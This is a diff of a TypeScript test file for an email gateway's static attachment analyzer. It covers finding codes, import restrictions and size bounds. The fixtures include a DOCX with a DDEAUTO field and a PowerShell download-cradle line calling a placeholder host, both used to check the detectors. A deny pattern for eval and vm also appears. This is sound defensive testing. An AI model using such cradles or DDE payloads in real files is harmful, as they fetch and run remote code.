@@ -1,9 +1,14 @@
 import { randomBytes } from 'node:crypto';
 import { readdirSync, readFileSync } from 'node:fs';
 import { join } from 'node:path';
-import { SANDBOX_FINDING_CODES } from '@email-gateway/security-contracts';
+import { ATTACHMENT_STATIC_CODES, SANDBOX_FINDING_CODES } from '@email-gateway/security-contracts';
 import { describe, expect, it } from 'vitest';
-import { STATIC_FINDING_CODES, type AnalysisResult } from './analysis';
+import {
+  ANALYSIS_BOUNDS,
+  resolveBounds,
+  STATIC_FINDING_CODES,
+  type AnalysisResult,
+} from './analysis';
 import { analyzeSample, STATIC_SUPPORTED_TYPES } from './analyze';
 import { CompoundFile } from './cfb';
 import {
@@ -30,6 +35,12 @@ describe('static analyzer vocabulary', () => {
     for (const code of STATIC_FINDING_CODES) expect(SANDBOX_FINDING_CODES).toContain(code);
   });
 
+  it('maps every code but static.office_macro to an attachment code (ATP-3 SA3)', () => {
+    expect([...ATTACHMENT_STATIC_CODES].sort()).toEqual(
+      STATIC_FINDING_CODES.filter((code) => code !== 'static.office_macro').sort(),
+    );
+  });
+
   it('supports every default platform sandbox file type', () => {
     for (const type of [
       'pdf',
@@ -51,31 +62,31 @@ describe('static analyzer vocabulary', () => {
     expect(STATIC_SUPPORTED_TYPES).not.toContain('png');
   });
 
-  it('keeps the analyzer child module graph to node built-ins and this directory', () => {
-    const dir = join(__dirname, '..');
-    const files = [
-      'analyzer-child.ts',
-      'protocol.ts',
-      ...readdirSync(__dirname)
-        .filter((f) => f.endsWith('.ts') && !f.includes('.test'))
-        .map((f) => `analyzers/${f}`),
-    ];
+  it('keeps the package module graph to node built-ins and relative files', () => {
+    const files = readdirSync(__dirname).filter((f) => f.endsWith('.ts') && !f.includes('.test'));
+    expect(files).toContain('index.ts');
+    let specifiers = 0;
     for (const file of files) {
-      const source = readFileSync(join(dir, file), 'utf8');
-      for (const match of source.matchAll(/^import[^'"]*['"]([^'"]+)['"]/gm)) {
-        const spec = match[1] as string;
-        expect(
-          spec.startsWith('./') || spec.startsWith('../') || spec.startsWith('node:'),
-          `${file}: ${spec}`,
-        ).toBe(true);
+      const source = readFileSync(join(__dirname, file), 'utf8');
+      for (const match of source.matchAll(
+        /^(?:import|export)\b[^;'"]*?\bfrom\s+['"]([^'"]+)['"]|^import\s+['"]([^'"]+)['"]|\brequire\(\s*['"]([^'"]+)['"]/gm,
+      )) {
+        const spec = (match[1] ?? match[2] ?? match[3]) as string;
+        specifiers += 1;
+        expect(spec.startsWith('./') || spec.startsWith('node:'), `${file}: ${spec}`).toBe(true);
         expect(spec, `${file} imports child_process`).not.toContain('child_process');
-        expect(spec.startsWith('../../'), `${file}: ${spec} leaves the static directory`).toBe(
-          false,
-        );
       }
       // No evaluation: a real call is `eval(`; the analyzers' patterns spell `eval\s*\(`.
       expect(source).not.toMatch(/\beval\(|new Function\(|from 'node:vm'|require\('(node:)?vm'\)/);
     }
+    expect(specifiers).toBeGreaterThan(20);
+  });
+
+  it('declares no runtime dependency', () => {
+    const pkg = JSON.parse(readFileSync(join(__dirname, '..', 'package.json'), 'utf8')) as {
+      dependencies?: Record<string, string>;
+    };
+    expect(Object.keys(pkg.dependencies ?? {})).toEqual([]);
   });
 });
 
@@ -538,5 +549,45 @@ describe('hostile input (fuzz-style)', () => {
     for (const type of STATIC_SUPPORTED_TYPES) {
       expect(() => analyzeSample(randomBytes(4096), type)).not.toThrow();
     }
+  });
+});
+
+describe('analysis bounds option (step ATP-3 SA1)', () => {
+  const ddeDocx = buildDocx({
+    'word/document.xml':
+      '<w:document><w:body><w:p><w:r><w:instrText> DDEAUTO c:\\\\x "y"</w:instrText></w:r></w:p></w:body></w:document>',
+  });
+
+  it('keeps the defaults when no or out-of-range bounds are given', () => {
+    expect(resolveBounds()).toEqual({
+      inflateTotalBytes: ANALYSIS_BOUNDS.inflateTotalBytes,
+      inflateEntryBytes: ANALYSIS_BOUNDS.inflateEntryBytes,
+      textBytes: ANALYSIS_BOUNDS.textBytes,
+    });
+    expect(resolveBounds({ inflateTotalBytes: 0, inflateEntryBytes: -1, textBytes: 1.5 })).toEqual(
+      resolveBounds(),
+    );
+    // A caller can only tighten the bounds, never widen them.
+    expect(resolveBounds({ textBytes: ANALYSIS_BOUNDS.textBytes * 2 }).textBytes).toBe(
+      ANALYSIS_BOUNDS.textBytes,
+    );
+    expect(analyzeSample(ddeDocx, 'ooxml_word', {})).toEqual(analyzeSample(ddeDocx, 'ooxml_word'));
+  });
+
+  it('applies a tighter inflate budget', () => {
+    expect(codes(analyzeSample(ddeDocx, 'ooxml_word'))).toContain('static.office_dde');
+    expect(
+      codes(analyzeSample(ddeDocx, 'ooxml_word', { bounds: { inflateTotalBytes: 8 } })),
+    ).not.toContain('static.office_dde');
+  });
+
+  it('applies a tighter text bound', () => {
+    const script = Buffer.from(
+      `${'#'.repeat(4096)}\n(New-Object Net.WebClient).DownloadString('http://cradle.example.test/a')`,
+    );
+    expect(codes(analyzeSample(script, 'script_ps1'))).toContain('static.script_download_cradle');
+    expect(
+      codes(analyzeSample(script, 'script_ps1', { bounds: { textBytes: 1024 } })),
+    ).not.toContain('static.script_download_cradle');
   });
 });
